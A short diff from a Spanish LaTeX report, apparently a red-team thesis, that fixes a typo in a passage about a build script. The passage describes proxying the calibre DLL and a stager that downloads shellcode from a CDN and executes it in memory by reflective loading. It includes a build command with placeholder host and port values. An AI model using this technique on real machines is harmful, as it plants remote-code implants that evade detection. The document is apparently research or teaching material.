@@ -177,7 +177,7 @@ uv run --with pefile python build.py --lhost <IP_CDN> --lport <PUERTO_HTTP> \
     --payload-path /<IMPLANTE>.bin
 \end{verbatim}
 
-\texttt{build.py} \cite{exports_py} automatiza los dos pasos manuales descritos en la Sección~\ref{sec:weaponizacion-dll}: primero genera el fichero \texttt{.def} con un \textit{forwarder} por cada exportación de la \acrshort{dll} real hacia \texttt{calibre-launcher-old.dll} (\acrshort{dll} proxying) y después compila \texttt{stager/stager.c} con clang/lld. El stager resultante descarga el \textit{shellcode} del \acrshort{cdn} al se cargado y lo ejecuta en memoria mediante carga reflectiva, sin escribirlo en disco. Salida:
+\texttt{build.py} \cite{exports_py} automatiza los dos pasos manuales descritos en la Sección~\ref{sec:weaponizacion-dll}: primero genera el fichero \texttt{.def} con un \textit{forwarder} por cada exportación de la \acrshort{dll} real hacia \texttt{calibre-launcher-old.dll} (\acrshort{dll} proxying) y después compila \texttt{stager/stager.c} con clang/lld. El stager resultante descarga el \textit{shellcode} del \acrshort{cdn} al ser cargado y lo ejecuta en memoria mediante carga reflectiva, sin escribirlo en disco. Salida:
 
 \begin{verbatim}
 build/
